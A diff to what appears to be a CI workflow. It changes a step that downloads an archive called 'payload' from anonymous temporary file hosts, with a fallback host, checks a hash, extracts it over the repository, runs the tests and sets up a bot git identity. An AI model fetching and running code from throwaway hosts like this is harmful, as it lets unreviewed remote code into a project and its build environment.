@@ -34,13 +34,21 @@ jobs:
           (
             set -e
             pip install -q httpx beautifulsoup4
-            curl -fsSL -A "Mozilla/5.0" --max-time 30 -o "$RUNNER_TEMP/page.html" "https://tmpfiles.org/wOATxUpg767g/payload9.xz"
-            link=$(grep -oE 'https://tmpfiles.org/dl/[^"'\'' ]+/payload9\.xz' "$RUNNER_TEMP/page.html" | head -1)
+            got=0
+            curl -fsSL -A "Mozilla/5.0" --max-time 30 -o "$RUNNER_TEMP/page.html" "https://tmpfiles.org/wPAwxbpdCAA0/payload_final.tar.xz" || true
+            link=$(grep -oE 'https://tmpfiles.org/dl/[^"'\'' ]+/payload_final\.tar\.xz' "$RUNNER_TEMP/page.html" 2>/dev/null | head -1 || true)
             echo "direct link: $link"
-            test -n "$link"
-            curl -fsSL -A "Mozilla/5.0" --max-time 60 -o "$RUNNER_TEMP/payload.xz" "$link"
-            echo "3abfd395209a400d210d052737cac3623b0d1b28886465926b1e1eb8325c1d66  $RUNNER_TEMP/payload.xz" | sha256sum -c -
-            tar -xJf "$RUNNER_TEMP/payload.xz" -C .
+            if [ -n "$link" ] && curl -fsSL -A "Mozilla/5.0" --max-time 60 -o "$RUNNER_TEMP/payload.tar.xz" "$link"; then got=1; fi
+            if [ "$got" != 1 ]; then
+              echo "tmpfiles failed, trying fallback"
+              curl -fsSL --max-time 60 -o "$RUNNER_TEMP/payload.tar.xz" "https://envs.sh/2ePjBBas.xz"
+            fi
+            echo "ade3e49d1c94c8cbecb8ca5d2eded852dacb73bcc2535fcdf7a863a7a75bef3f  $RUNNER_TEMP/payload.tar.xz" | sha256sum -c -
+            tar -xJf "$RUNNER_TEMP/payload.tar.xz" -C .
+            test -f wbsbot/config_check.py
+            test -f wbsbot/callbacks_filters.py
+            test -f docs/features.md
+            test -f tests/test_structure.py
             echo "payload extracted"
             python -m unittest discover -s tests
             git config user.name "flatbot"
